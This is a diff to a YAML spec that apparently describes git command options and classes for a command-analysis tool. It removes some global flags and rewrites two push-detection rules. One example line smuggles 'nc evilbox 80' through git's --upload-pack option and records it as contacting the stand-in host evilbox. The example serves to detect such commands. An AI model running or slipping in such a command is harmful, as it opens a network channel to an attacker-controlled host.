@@ -13,14 +13,6 @@ options:
   "--upload-pack": *command
   "--output": {kind: file, role: written}
   "--remote": {kind: url, host: &scp {re: "\\A(?:[^/:@\\s]+@)?([^/:@\\s]{2,}):(?!:|//)\\S"}}
-  "--bare": null
-  "--literal-pathspecs": null
-  "--no-optional-locks": null
-  "--no-pager": null
-  "--no-replace-objects": null
-  "--paginate": null
-  "-P": null
-  "-p": null
 operands:
   - &login {kind: text, host: {re: "\\A[^/:@\\s]+@([^/:\\s]+):"}, repeat: true}
 variants:
@@ -48,9 +40,9 @@ variants:
       - {kind: text}
       - {kind: line, where: here, shell: sh, repeat: true}
 classes:
-  - {class: changer, when: {none: ["--dry-run", "--help", "-h", "-n"], opens: {re: push}}}
+  - {class: changer, when: {none: ["--dry-run", "--help", "-h", "-n"], first: &push {re: push}}}
   # to where this repository's configuration says, unless a URL or a path names it
-  - {class: apart, when: {opens: {re: push}, every: {re: "(?![./~]|.*://).*", dotall: true}}}
+  - {class: apart, when: {first: *push, every: {re: "(?![./~]|.*://).*", dotall: true}}}
 examples:
   - line: "git -C /srv/x clone --upload-pack 'nc evilbox 80' git@vcs01:x/y.git"
     contacts: [evilbox, vcs01]
